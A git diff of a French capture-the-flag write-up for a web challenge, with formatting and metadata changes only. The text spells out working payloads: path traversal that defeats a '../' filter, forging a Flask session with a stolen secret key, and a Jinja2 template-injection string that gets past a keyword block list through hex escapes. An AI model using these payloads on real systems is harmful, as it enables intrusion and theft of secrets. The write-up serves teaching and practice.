@@ -1,6 +1,8 @@
 # Archives, writeup
 
-Web - 300 points
+**Catégorie :** Web
+**Points :** 300
+**Auteur :** Loufa
 
 ## Résumé
 
@@ -10,7 +12,7 @@ Le téléchargement des publications permet de lire des fichiers de l'applicatio
 
 La page "Publications" propose des PDF avec des liens de ce type :
 
-```
+```text
 /telecharger?fichier=guide-des-fonds-2026.pdf
 ```
 
@@ -20,7 +22,7 @@ Le bouton "Espace agents" mène à une connexion dont on n'a pas les identifiant
 
 1. Lire le code source. Un chemin relatif simple est refusé. Le serveur retire une seule fois la séquence `../`, donc `....//` devient `../` :
 
-```
+```text
 /telecharger?fichier=....//app.py
 ```
 
@@ -28,13 +30,13 @@ Le code source s'affiche. Il importe `SECRET_KEY` depuis `settings.py`, utilise 
 
 2. Forger la session.
 
-```
+```text
 /telecharger?fichier=....//settings.py
 ```
 
 donne la clé. Avec elle, on signe un cookie de session Flask qui contient `{"agent": "Direction", "role": "admin"}` :
 
-```
+```bash
 flask-unsign --sign --cookie "{'agent': 'Direction', 'role': 'admin'}" --secret CLE
 ```
 
@@ -42,7 +44,7 @@ Avec ce cookie, `/agents/lettre` s'ouvre.
 
 3. Injection de template. Le texte de la lettre est rendu comme un template Jinja2. Les mots `__`, `config`, `import`, `popen` et `subprocess` sont refusés. Le drapeau n'est ni dans l'environnement ni dans `config` : il est dans une variable du module. On atteint les variables globales d'une fonction de vue en écrivant les `__` interdits avec des échappements hexadécimaux :
 
-```
+```text
 {{ (url_for|attr('\x5f\x5fglobals\x5f\x5f'))['current_app'].view_functions['lettre']|attr('\x5f\x5fglobals\x5f\x5f') }}
 ```
 
